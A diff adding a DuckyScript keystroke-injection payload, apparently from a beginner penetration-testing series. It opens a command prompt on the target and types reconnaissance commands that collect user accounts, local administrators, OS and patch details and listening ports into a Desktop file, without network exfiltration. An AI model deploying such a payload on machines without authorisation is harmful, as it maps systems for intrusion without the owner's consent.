@@ -1,0 +1,48 @@
+REM ============================================================
+REM  02 WHOAMI COLLECT  -  beginner
+REM ============================================================
+REM   What it proves: the machine will answer questions about
+REM   itself without any permission prompt.
+REM
+REM   Result is a text file on the target's Desktop. You read it
+REM   afterwards, or ask the client to send it to you. Nothing is
+REM   exfiltrated - there is no network in this script.
+REM
+REM   This is the standard first step of every real assessment:
+REM   find out what you are standing on before touching it.
+REM ============================================================
+
+DELAY 1200
+GUI r
+DELAY 600
+STRING cmd
+DELAY 500
+ENTER
+DELAY 900
+
+REM --- identity of the machine and the user -------------
+STRINGLN whoami > "%USERPROFILE%\Desktop\vajra-whoami.txt"
+DELAY 300
+STRINGLN hostname >> "%USERPROFILE%\Desktop\vajra-whoami.txt"
+DELAY 300
+STRINGLN systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type" /C:"Domain" >> "%USERPROFILE%\Desktop\vajra-whoami.txt"
+DELAY 900
+
+REM --- who else is on this box --------------------------
+STRINGLN net user >> "%USERPROFILE%\Desktop\vajra-whoami.txt"
+DELAY 400
+STRINGLN net localgroup administrators >> "%USERPROFILE%\Desktop\vajra-whoami.txt"
+DELAY 400
+
+REM --- is it patched / is the answer already known -------
+STRINGLN wmic qfe list brief | more >> "%USERPROFILE%\Desktop\vajra-whoami.txt"
+DELAY 1200
+
+REM --- what is listening locally ------------------------
+STRINGLN netstat -ano | findstr LISTENING >> "%USERPROFILE%\Desktop\vajra-whoami.txt"
+DELAY 800
+
+STRINGLN exit
+
+REM The file is the evidence. It stays on their machine, in the open,
+REM named vajra-whoami.txt - a client can see exactly what was taken.
